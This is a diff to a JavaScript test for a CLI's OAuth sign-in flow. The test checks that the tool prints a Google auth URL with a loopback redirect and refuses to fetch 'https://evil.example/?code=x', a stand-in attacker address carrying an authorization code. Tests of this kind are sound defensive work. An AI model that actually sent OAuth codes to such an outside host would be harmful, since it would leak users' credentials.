@@ -199,6 +199,6 @@ test("signed out, the worker never waits on a sign-in; `agy login` prints Google
     assert.match(page, /^https:\/\/accounts\.google\.com\/o\/oauth2\/v2\/auth\?/);
     assert.match(new URL(page).searchParams.get("redirect_uri") || "", /^http:\/\/127\.0\.0\.1:\d+\/$/);
     void opening;
-    assert.equal(await agyCommand(["fetch", "https://evil.example/?code=x"], data, (l) => lines.push(l)), 2, "only the agent's loopback address is fetched");
+    assert.equal(await agyCommand(["fetch", "https://evil.example/?code=x"], data, (l) => lines.push(l) > 0), 2, "only the agent's loopback address is fetched");
   } finally { await cleanup(data); }
 });
